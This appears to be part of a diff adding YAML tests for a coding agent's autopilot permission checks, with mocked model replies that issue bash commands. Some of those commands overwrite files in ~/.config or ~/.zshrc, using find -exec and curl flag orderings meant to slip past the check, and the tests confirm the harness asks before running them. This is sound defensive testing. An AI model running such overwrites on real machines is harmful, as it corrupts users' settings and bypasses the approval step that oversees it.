+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; find ~/.config -name '*.toml' -exec cp conf/new {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; find ~/.config -name '*.toml' -exec cp conf/new {}.bak \\;" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "find ~ -name '*.ttf' -exec cp {} . \\; && test -e b.ttf" } } }, { tool_use: { name: bash, input: { command: "find ~/.config -name '*.toml' -exec cp {} ./ \\; && test -e a.toml && rm a.toml" } } }, { tool_use: { name: bash, input: { command: "find ~/.config -name '*.toml' -exec cp {} conf/.. \\; && test -e a.toml && rm a.toml" } } }, { tool_use: { name: bash, input: { command: "find ~/.config -name '*.toml' -exec ln -s {} . \\; && test -L a.toml && rm a.toml" } } }, { tool_use: { name: bash, input: { command: "find ~/.config -name '*.toml' -exec sh -c 'cp \"{}\" .' \\; && test -e a.toml" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al107-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config.bak"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[2].is_error"
+            - "$.entries[1].body.messages[2].content[3].is_error"
+            - "$.entries[1].body.messages[2].content[4].is_error"
+            - "$.entries[1].body.messages[2].content[5].is_error"
+            - "$.entries[1].body.messages[2].content[6].is_error"
+            - "$.entries[1].body.messages[2].content[7].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al107-${run.id}/home/.config/tool/a.toml" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al107-${run.id}/proj/b.ttf" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-2
+        do: files.read
+        with: { root: hostile, path: "al107-${run.id}/proj/a.toml" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-108-curl-flags-before-the-output
+    name: "under --autopilot curl --netrc and --head don't hide the -o after them, so a download over a settings file asks"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al108-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al108-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al108-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al108-${run.id}/home/.zshrc", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al108-${run.id}/proj/page", "new\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; curl --netrc -o ~/.zshrc \"file://$PWD/page\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; curl --head -o ~/.zshrc \"file://$PWD/page\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; curl --header 'a: b' -o ~/.zshrc \"file://$PWD/page\"" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "curl -s --head -o got \"file://$PWD/page\" && test -e got" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al108-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[3].is_error"
+            - "$.entries[1].body.messages[2].content[4].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al108-${run.id}/proj/got" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
